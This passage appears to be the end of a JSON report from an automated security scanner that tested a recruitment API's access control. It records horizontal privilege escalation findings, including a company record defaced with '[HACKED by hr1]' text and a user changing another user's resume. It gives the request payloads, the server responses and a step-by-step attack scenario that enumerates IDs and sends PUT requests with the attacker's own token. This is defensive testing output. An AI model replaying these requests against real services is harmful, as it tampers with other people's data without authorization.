+            "name": "[HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 1)",
+            "description": "\ud83d\udd34 Company \u0111\u00e3 b\u1ecb hr1 s\u1eeda th\u00e0nh c\u00f4ng - HPE vulnerability!",
+            "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - Modified by hr1",
+            "logo": "https://hacked-logo.com/pwned.png"
+          },
+          "response_body": "{\n  \"statusCode\": 200,\n  \"error\": null,\n  \"message\": \"CALL API SUCCESS\",\n  \"data\": {\n    \"id\": 1,\n    \"name\": \"[HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 1)\",\n    \"description\": \"\ud83d\udd34 Company \u0111\u00e3 b\u1ecb hr1 s\u1eeda th\u00e0nh c\u00f4ng - HPE vulnerability!\",\n    \"address\": \"\u0110\u1ecba ch\u1ec9 m\u1edbi - Modified by hr1\",\n    \"logo\": \"https://hacked-logo.com/pwned.png\",\n    \"createdAt\": \"2025-12-17T12:26:46.704976Z\",\n    \"updatedAt\": \"2025-12-18T01:36:20.840952200Z\",\n    \"createdBy\": \"\",\n    \"updatedBy\": \"hr1@gmail.com\"\n  }\n}",
+          "vulnerability_type": "Horizontal Privilege Escalation (HPE)",
+          "owasp_category": "A01:2021 - Broken Access Control",
+          "cvss_score": "8.5 (High/Critical)",
+          "business_impact": "Data tampering, unauthorized modification, trust violation"
+        }
+      },
+      {
+        "type": "HORIZONTAL_PRIVILEGE_ESCALATION",
+        "severity": "CRITICAL",
+        "endpoint": "PUT /api/v1/resumes",
+        "vulnerable_endpoint_pattern": "PUT /api/v1/resumes",
+        "method": "PUT",
+        "path": "/api/v1/resumes",
+        "description": "\ud83d\udd34 HORIZONTAL PRIVILEGE ESCALATION: user1 c\u00f3 th\u1ec3 s\u1eeda resume c\u1ee7a user2 (Broken Access Control)",
+        "role": "User (user1)",
+        "expected": "user1 KH\u00d4NG N\u00caN s\u1eeda \u0111\u01b0\u1ee3c resume c\u1ee7a user2 \u2192 Expect HTTP 403 Forbidden",
+        "actual": "user1 \u0110\u00c3 S\u1eecA TH\u00c0NH C\u00d4NG resume c\u1ee7a user2 \u2192 Got HTTP 200 \u2713",
+        "details": {
+          "role": "User (user1)",
+          "expected_status": "403 Forbidden",
+          "actual_status": "200 OK",
+          "victim_resume_id": 4
+        },
+        "evidence": "\ud83d\udd0d Evidence of vulnerability:\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\nAttacker: user1 (using their valid JWT token)\nVictim: user2\nTarget Resume ID: 4\nOriginal Status: APPROVED\nRequest: PUT /api/v1/resumes\nPayload: {\n  \"id\": 4,\n  \"status\": \"APPROVED\"\n}\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\nResponse Status: HTTP 200 \u2713 SUCCESS (SHOULD BE 403!)\nResponse Body: {\n  \"statusCode\": 200,\n  \"error\": null,\n  \"message\": \"Update a resume\",\n  \"data\": {\n    \"updatedAt\": null,\n    \"updatedBy\": null\n  }\n}\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\n\ud83d\udd34 API KH\u00d4NG KI\u1ec2M TRA OWNERSHIP - CHO PH\u00c9P USER1 S\u1eecA RESUME C\u1ee6A USER2!\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501",
+        "attack_scenario": "\n\u2554\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2557\n\u2551          K\u1ecaCH B\u1ea2N T\u1ea4N C\u00d4NG CHI TI\u1ebeT (Attack Scenario)        \u2551\n\u255a\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u255d\n\n1\ufe0f\u20e3  Attacker (user1) \u0111\u0103ng nh\u1eadp h\u1ee3p l\u1ec7 v\u00e0 l\u1ea5y JWT token\n2\ufe0f\u20e3  Attacker g\u1ecdi GET /api/v1/resumes ho\u1eb7c brute-force ID \u0111\u1ec3 t\u00ecm resume_id c\u1ee7a victim\n3\ufe0f\u20e3  Attacker t\u00ecm \u0111\u01b0\u1ee3c resume_id c\u1ee7a user2: 4\n4\ufe0f\u20e3  Attacker chu\u1ea9n b\u1ecb payload PUT v\u1edbi resume_id c\u1ee7a victim\n5\ufe0f\u20e3  Attacker g\u1eedi PUT /api/v1/resumes v\u1edbi token c\u1ee7a m\u00ecnh\n6\ufe0f\u20e3  API KH\u00d4NG KI\u1ec2M TRA ownership \u2192 Tr\u1ea3 v\u1ec1 HTTP 200\n7\ufe0f\u20e3  Resume c\u1ee7a user2 \u0111\u00e3 b\u1ecb user1 thay \u0111\u1ed5i th\u00e0nh c\u00f4ng! \u2713\n\n\ud83d\udd34 T\u00e1c \u0111\u1ed9ng: Attacker c\u00f3 th\u1ec3 s\u1eeda \u0111\u1ed5i resume c\u1ee7a users kh\u00e1c\n\ud83d\udd34 Risk: Data tampering, unauthorized status changes, privacy breach\n"
+      }
+    ],
+    "overview_report": "reports/html\\report_overview.html",
+    "detail_report": "reports/html\\report_detail.html",
+    "json_report": "reports/json/report_20251218_083621.json",
+    "report_files": {
+      "overview": "reports/html\\report_overview.html",
+      "detail": "reports/html\\report_detail.html",
+      "json": "reports/json/report_20251218_083621.json"
+    },
+    "timestamp": "20251218_083621"
+  }
+}
